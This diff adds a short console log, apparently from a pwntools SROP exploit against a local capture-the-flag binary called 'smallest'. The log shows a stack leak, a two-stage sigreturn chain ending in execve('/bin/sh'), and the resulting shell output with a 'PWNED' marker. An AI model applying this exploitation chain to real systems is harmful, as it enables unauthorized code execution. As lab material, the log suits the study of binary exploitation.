@@ -1,0 +1,24 @@
+Warning: _curses.error: setupterm: could not find terminfo database
+
+Terminal features will not be available.  Consider setting TERM variable to your current terminal name (or xterm).
+[+] entry = 0x4000b0
+[+] start 处是 read(0, rsp, 0x400); ret
+[x] Starting local process '/home/user/srop_final/binaries/smallest'
+[+] Starting local process '/home/user/srop_final/binaries/smallest': pid 1463
+[+] 泄漏数据长度 = 1024
+[+] stack = 0x7fff500f2720
+[*] stack leak = 0x7fff500f2720
+[*] payload1 = 0x140 字节（start + 8 填充 + frame）
+[*] 第一次 sigreturn -> read(0, stack, 0x400)
+[*] 第二次 sigreturn -> execve("/bin/sh", 0, 0)
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 6B
+[x] Receiving all data: 54B
+[x] Receiving all data: 61B
+[+] Receiving all data: Done (61B)
+[*] Stopped process '/home/user/srop_final/binaries/smallest' (pid 1463)
+PWNED
+uid=1234(user) gid=1234(user) groups=1234(user)
+x86_64
+[+] 验证标记 PWNED 已出现，exploit 成功
